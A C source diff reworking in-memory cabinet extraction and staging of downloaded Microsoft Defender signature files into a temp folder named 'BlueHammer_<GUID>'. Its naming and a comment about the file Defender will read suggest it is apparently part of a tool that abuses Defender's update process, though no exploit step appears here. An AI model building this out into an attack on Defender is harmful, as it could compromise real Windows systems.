@@ -11,16 +11,22 @@
 // FDI callback context for in-memory cabinet extraction
 // ---------------------------------------------------------------------------
 
+// Per-output-file state. Used as the "handle" returned from fdintCOPY_FILE
+// so that subsequent FdiWrite/FdiClose calls land on the right buffer.
+typedef struct _CAB_OUT {
+    CAB_FILE* node;       // node in the output linked list
+    DWORD     cbWritten;  // current write offset
+} CAB_OUT;
+
 typedef struct _CAB_MEM_CTX {
     // Input cabinet data
-    PBYTE   pCabData;
-    DWORD   cbCabData;
-    DWORD   dwReadOffset;
+    PBYTE       pCabData;
+    DWORD       cbCabData;
+    DWORD       dwReadOffset;
 
-    // Output extracted data
-    PBYTE   pOutput;
-    DWORD   cbOutput;
-    DWORD   cbOutputAlloc;
+    // Output linked list (head)
+    CAB_FILE*   pHead;
+    CAB_FILE*   pTail;
 } CAB_MEM_CTX;
 
 // FDI memory callbacks
@@ -30,70 +36,84 @@ static FNFREE(FdiFree)      { HeapFree(GetProcessHeap(), 0, pv); }
 // Global context for FDI callbacks (FDI passes file handles, not user context)
 static CAB_MEM_CTX* g_pFdiCtx = NULL;
 
-// FDI file I/O callbacks — operate on in-memory buffer via global context
-// hf == 0x1000 means cabinet input, hf == 0x2000 means output
-#define FDI_HANDLE_CAB    0x1000
-#define FDI_HANDLE_OUTPUT 0x2000
+// Sentinel handle for the cabinet input stream
+#define FDI_HANDLE_CAB    ((INT_PTR)0x1000)
 
 static FNOPEN(FdiOpen)
 {
-    // FDI opens the cabinet file by name — return our input handle marker
-    return (INT_PTR)FDI_HANDLE_CAB;
+    return FDI_HANDLE_CAB;
 }
 
 static FNREAD(FdiRead)
 {
-    if (!g_pFdiCtx) return -1;
-
-    // Only read from the cabinet input
-    DWORD cbAvail = g_pFdiCtx->cbCabData - g_pFdiCtx->dwReadOffset;
-    DWORD cbCopy = (cb < (UINT)cbAvail) ? cb : cbAvail;
-
-    memcpy(pv, g_pFdiCtx->pCabData + g_pFdiCtx->dwReadOffset, cbCopy);
-    g_pFdiCtx->dwReadOffset += cbCopy;
-    return (UINT)cbCopy;
+    if (hf == FDI_HANDLE_CAB) {
+        if (!g_pFdiCtx) return -1;
+        DWORD cbAvail = g_pFdiCtx->cbCabData - g_pFdiCtx->dwReadOffset;
+        DWORD cbCopy = (cb < (UINT)cbAvail) ? cb : cbAvail;
+        memcpy(pv, g_pFdiCtx->pCabData + g_pFdiCtx->dwReadOffset, cbCopy);
+        g_pFdiCtx->dwReadOffset += cbCopy;
+        return (UINT)cbCopy;
+    }
+    return 0;
 }
 
 static FNWRITE(FdiWrite)
 {
-    if (!g_pFdiCtx) return -1;
-
-    // Write extracted data to output buffer
-    DWORD cbNeeded = g_pFdiCtx->cbOutput + cb;
-    if (cbNeeded > g_pFdiCtx->cbOutputAlloc) {
-        DWORD cbNew = g_pFdiCtx->cbOutputAlloc ? g_pFdiCtx->cbOutputAlloc * 2 : 65536;
-        while (cbNew < cbNeeded) cbNew *= 2;
-        PBYTE pNew = (PBYTE)HeapReAlloc(GetProcessHeap(), 0, g_pFdiCtx->pOutput, cbNew);
-        if (!pNew) return -1;
-        g_pFdiCtx->pOutput = pNew;
-        g_pFdiCtx->cbOutputAlloc = cbNew;
-    }
-
-    memcpy(g_pFdiCtx->pOutput + g_pFdiCtx->cbOutput, pv, cb);
-    g_pFdiCtx->cbOutput += cb;
-    return cb;
+    if (hf == FDI_HANDLE_CAB) return -1;
+    CAB_OUT* out = (CAB_OUT*)hf;
+    if (!out || !out->node || !out->node->pData) return -1;
+    if (out->cbWritten + cb > out->node->cbData) return -1;
+    memcpy(out->node->pData + out->cbWritten, pv, cb);
+    out->cbWritten += cb;
+    return (UINT)cb;
 }
 
-static FNCLOSE(FdiClose) { return 0; }
+static FNCLOSE(FdiClose)
+{
+    if (hf == FDI_HANDLE_CAB) return 0;
+    CAB_OUT* out = (CAB_OUT*)hf;
+    if (out) HeapFree(GetProcessHeap(), 0, out);
+    return 0;
+}
+
 static FNSEEK(FdiSeek)
 {
-    if (!g_pFdiCtx) return -1;
-
-    switch (seektype) {
-    case SEEK_SET: g_pFdiCtx->dwReadOffset = dist; break;
-    case SEEK_CUR: g_pFdiCtx->dwReadOffset += dist; break;
-    case SEEK_END: g_pFdiCtx->dwReadOffset = g_pFdiCtx->cbCabData + dist; break;
+    if (hf == FDI_HANDLE_CAB) {
+        if (!g_pFdiCtx) return -1;
+        switch (seektype) {
+        case SEEK_SET: g_pFdiCtx->dwReadOffset = dist; break;
+        case SEEK_CUR: g_pFdiCtx->dwReadOffset += dist; break;
+        case SEEK_END: g_pFdiCtx->dwReadOffset = g_pFdiCtx->cbCabData + dist; break;
+        }
+        return g_pFdiCtx->dwReadOffset;
     }
-    return g_pFdiCtx->dwReadOffset;
+    return 0;
 }
 
-// FDI notification callback
 static FNFDINOTIFY(FdiNotify)
 {
     switch (fdint) {
-    case fdintCOPY_FILE:
-        // Return output handle marker — FDI will pass this to write/close
-        return (INT_PTR)FDI_HANDLE_OUTPUT;
+    case fdintCOPY_FILE: {
+        // Skip the installer wrapper — only the .vdm/.dll signature files matter.
+        if (pfdin->psz1 && _stricmp(pfdin->psz1, "MpSigStub.exe") == 0)
+            return 0;
+
+        CAB_FILE* node = (CAB_FILE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(CAB_FILE));
+        if (!node) return -1;
+        strncpy(node->szName, pfdin->psz1 ? pfdin->psz1 : "", MAX_PATH - 1);
+        node->cbData = pfdin->cb;
+        node->pData  = (PBYTE)HeapAlloc(GetProcessHeap(), 0, pfdin->cb);
+        if (!node->pData) { HeapFree(GetProcessHeap(), 0, node); return -1; }
+
+        if (!g_pFdiCtx->pHead) g_pFdiCtx->pHead = node;
+        if (g_pFdiCtx->pTail)  g_pFdiCtx->pTail->next = node;
+        g_pFdiCtx->pTail = node;
+
+        CAB_OUT* out = (CAB_OUT*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, sizeof(CAB_OUT));
+        if (!out) return -1;
+        out->node = node;
+        return (INT_PTR)out;
+    }
 
     case fdintCLOSE_FILE_INFO:
         return TRUE;
@@ -167,24 +187,17 @@ BOOL ParsePEResourceCab(PBYTE pPE, DWORD cbPE, PBYTE* ppCab, DWORD* pcbCab)
 // In-memory cabinet extraction using FDI
 // ---------------------------------------------------------------------------
 
-BOOL ExtractCabinetInMemory(PBYTE pCab, DWORD cbCab, PBYTE* ppOut, DWORD* pcbOut)
+BOOL ExtractCabinetInMemory(PBYTE pCab, DWORD cbCab, CAB_FILE** ppFiles)
 {
     ERF erf = { 0 };
     CAB_MEM_CTX ctx = { 0 };
 
-    ctx.pCabData = pCab;
-    ctx.cbCabData = cbCab;
+    ctx.pCabData     = pCab;
+    ctx.cbCabData    = cbCab;
     ctx.dwReadOffset = 0;
-    ctx.pOutput = (PBYTE)HeapAlloc(GetProcessHeap(), 0, 65536);
-    ctx.cbOutput = 0;
-    ctx.cbOutputAlloc = 65536;
+    ctx.pHead = NULL;
+    ctx.pTail = NULL;
 
-    if (!ctx.pOutput) {
-        LOG_ERR("HeapAlloc failed for extraction buffer");
-        return FALSE;
-    }
-
-    // Set global context for FDI callbacks
     g_pFdiCtx = &ctx;
 
     HFDI hFdi = FDICreate(
@@ -192,45 +205,47 @@ BOOL ExtractCabinetInMemory(PBYTE pCab, DWORD cbCab, PBYTE* ppOut, DWORD* pcbOut
         FdiOpen, FdiRead, FdiWrite, FdiClose, FdiSeek,
         cpuUNKNOWN, &erf
     );
-
     if (!hFdi) {
         LOG_ERR("FDICreate failed: %d/%d", erf.erfOper, erf.erfType);
-        HeapFree(GetProcessHeap(), 0, ctx.pOutput);
         g_pFdiCtx = NULL;
         return FALSE;
     }
 
-    // FDICopy — cabinet name must be non-empty for FDI to call open
-    BOOL bResult = FDICopy(
-        hFdi,
-        "update.cab",   // cabinet filename (FDI passes to FdiOpen)
-        "",             // cabinet path
-        0,              // flags
-        FdiNotify,
-        NULL,           // decrypt function
-        NULL            // user context (we use global)
-    );
-
+    BOOL bResult = FDICopy(hFdi, (char*)"update.cab", (char*)"", 0, FdiNotify, NULL, NULL);
     FDIDestroy(hFdi);
     g_pFdiCtx = NULL;
 
-    if (!bResult || ctx.cbOutput == 0) {
-        LOG_ERR("FDICopy failed or produced no output");
-        HeapFree(GetProcessHeap(), 0, ctx.pOutput);
+    if (!bResult || !ctx.pHead) {
+        LOG_ERR("FDICopy failed or produced no files (op=%d type=%d)", erf.erfOper, erf.erfType);
+        FreeCabFiles(ctx.pHead);
         return FALSE;
     }
 
-    *ppOut = ctx.pOutput;
-    *pcbOut = ctx.cbOutput;
-    LOG_OK("Extracted %u bytes from cabinet", ctx.cbOutput);
+    DWORD nFiles = 0, cbTotal = 0;
+    for (CAB_FILE* p = ctx.pHead; p; p = p->next) { nFiles++; cbTotal += p->cbData; }
+    LOG_OK("Extracted %u files (%u bytes) from cabinet", nFiles, cbTotal);
+    for (CAB_FILE* p = ctx.pHead; p; p = p->next)
+        LOG_INFO("  - %s (%u bytes)", p->szName, p->cbData);
+
+    *ppFiles = ctx.pHead;
     return TRUE;
+}
+
+void FreeCabFiles(CAB_FILE* pFiles)
+{
+    while (pFiles) {
+        CAB_FILE* next = pFiles->next;
+        if (pFiles->pData) HeapFree(GetProcessHeap(), 0, pFiles->pData);
+        HeapFree(GetProcessHeap(), 0, pFiles);
+        pFiles = next;
+    }
 }
 
 // ---------------------------------------------------------------------------
 // Download Defender signature update
 // ---------------------------------------------------------------------------
 
-BOOL DownloadDefenderUpdate(PBYTE* ppPayload, DWORD* pcbOut)
+BOOL DownloadDefenderUpdate(CAB_FILE** ppFiles)
 {
     HINTERNET hInet = NULL;
     HINTERNET hUrl = NULL;
@@ -296,7 +311,7 @@ BOOL DownloadDefenderUpdate(PBYTE* ppPayload, DWORD* pcbOut)
         goto cleanup;
     }
 
-    if (!ExtractCabinetInMemory(pCab, cbCab, ppPayload, pcbOut)) {
+    if (!ExtractCabinetInMemory(pCab, cbCab, ppFiles)) {
         LOG_ERR("Failed to extract cabinet");
         goto cleanup;
     }
@@ -315,9 +330,13 @@ cleanup:
 // Stage extracted VDM files in temp directory
 // ---------------------------------------------------------------------------
 
-BOOL PrepareUpdateDirectory(PBYTE pPayload, DWORD cbPayload, WCHAR* wszOutDir)
+BOOL PrepareUpdateDirectory(CAB_FILE* pFiles, WCHAR* wszOutDir)
 {
-    // Create temp directory under Defender's update base
+    if (!pFiles) {
+        LOG_ERR("PrepareUpdateDirectory: empty file list");
+        return FALSE;
+    }
+
     WCHAR wszTemp[MAX_PATH];
     GetTempPathW(MAX_PATH, wszTemp);
 
@@ -327,38 +346,39 @@ BOOL PrepareUpdateDirectory(PBYTE pPayload, DWORD cbPayload, WCHAR* wszOutDir)
     StringFromGUID2(guid, wszGuid, 40);
 
     wsprintfW(wszOutDir, L"%s\\BlueHammer_%s", wszTemp, wszGuid);
-    CreateDirectoryW(wszOutDir, NULL);
-
-    // Write mpasbase.vdm — the file Defender will try to read
-    WCHAR wszVdm[MAX_PATH];
-    wsprintfW(wszVdm, L"%s\\mpasbase.vdm", wszOutDir);
-
-    HANDLE hFile = CreateFileW(
-        wszVdm,
-        GENERIC_WRITE,
-        0,
-        NULL,
-        CREATE_ALWAYS,
-        FILE_ATTRIBUTE_NORMAL,
-        NULL
-    );
-    if (hFile == INVALID_HANDLE_VALUE) {
-        LOG_ERR("Failed to create mpasbase.vdm: %u", GetLastError());
+    if (!CreateDirectoryW(wszOutDir, NULL)) {
+        LOG_ERR("CreateDirectoryW(%S) failed: %u", wszOutDir, GetLastError());
         return FALSE;
     }
 
-    DWORD cbWritten;
-    WriteFile(hFile, pPayload, cbPayload, &cbWritten, NULL);
-    CloseHandle(hFile);
+    DWORD nWritten = 0;
+    for (CAB_FILE* p = pFiles; p; p = p->next) {
+        WCHAR wszName[MAX_PATH];
+        MultiByteToWideChar(CP_ACP, 0, p->szName, -1, wszName, MAX_PATH);
 
-    // Write mpavbase.vdm (secondary file Defender expects)
-    wsprintfW(wszVdm, L"%s\\mpavbase.vdm", wszOutDir);
-    hFile = CreateFileW(wszVdm, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (hFile != INVALID_HANDLE_VALUE) {
-        WriteFile(hFile, pPayload, (cbPayload < 4096 ? cbPayload : 4096), &cbWritten, NULL);
+        WCHAR wszPath[MAX_PATH];
+        wsprintfW(wszPath, L"%s\\%s", wszOutDir, wszName);
+
+        HANDLE hFile = CreateFileW(
+            wszPath,
+            GENERIC_WRITE,
+            FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+            NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (hFile == INVALID_HANDLE_VALUE) {
+            LOG_ERR("Failed to create %S: %u", wszPath, GetLastError());
+            return FALSE;
+        }
+
+        DWORD cbWritten = 0;
+        if (!WriteFile(hFile, p->pData, p->cbData, &cbWritten, NULL) || cbWritten != p->cbData) {
+            LOG_ERR("WriteFile(%S) failed: %u", wszPath, GetLastError());
+            CloseHandle(hFile);
+            return FALSE;
+        }
         CloseHandle(hFile);
+        nWritten++;
     }
 
-    LOG_OK("Staged update directory: %S", wszOutDir);
+    LOG_OK("Staged %u files into: %S", nWritten, wszOutDir);
     return TRUE;
 }
